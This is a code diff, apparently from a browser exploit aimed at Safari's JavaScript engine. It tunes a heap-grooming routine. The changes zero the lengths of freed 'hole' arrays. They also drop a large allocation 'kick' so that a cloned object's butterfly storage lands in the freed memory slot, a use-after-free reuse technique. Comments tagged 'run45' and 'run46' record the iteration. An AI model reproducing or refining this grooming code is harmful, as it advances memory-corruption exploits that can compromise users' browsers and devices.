@@ -1300,8 +1300,8 @@ function runGroomAndLoad() {
 
     const channel2 = new MessageChannel();
     channel2.port2.onmessage = function () {
-      // run45: zero freed holes' .length so butterfly storage returns to JSValue Gigacage,
-      // then drop refs. Seps/guard (indices 1,3,5) stay alive via keepAlive.
+      // run46: zero freed holes' .length, then clone immediately — no kick.
+      // Seps/guard (indices 1,3,5) stay alive via keepAlive.
       try {
         if (holes[0]) holes[0].length = 0;
         if (holes[2]) holes[2].length = 0;
@@ -1311,26 +1311,19 @@ function runGroomAndLoad() {
       } catch (_) {}
       outerGraph = null;
       fillerGraph = null;
-      // 60 × 400K doubles (~192 MB) all in JSValue Gigacage — same cage as holes.
-      // Filling the cage forces a full GC on freed butterfly storage.
-      setTimeout(function () {
-        try {
-          const _kick = new Array(60);
-          for (let _ki = 0; _ki < 60; _ki++) {
-            _kick[_ki] = new Array(400000);
-            _kick[_ki].fill(0.5);
-          }
-          _kick.length = 0;
-          loadHistoryCritical();
-          try { history.replaceState(null, ""); } catch (_) {}
-        } catch (error) {
-          try { clearPredecessor(); } catch {}
-          retrySafe = true;
-          compositionError = error;
-          compositionState = -1;
-        }
-        reportComposition();
-      }, 0);
+      // run46: no kick — clone butterfly gets first access to freed finalHole space.
+      // kick arrays (JSValue Gigacage) were taking the freed slot before the clone could.
+      try {
+        loadHistoryCritical();
+        try { history.replaceState(null, ""); } catch (_) {}
+      } catch (error) {
+        try { clearPredecessor(); } catch {}
+        retrySafe = true;
+        compositionError = error;
+        compositionState = -1;
+      }
+      reportComposition();
+      return; // prevent fall-through to outer reportComposition()
     };
     channel2.port1.postMessage(0); // no transferables — just trigger async delivery
     channel2.port1.close();
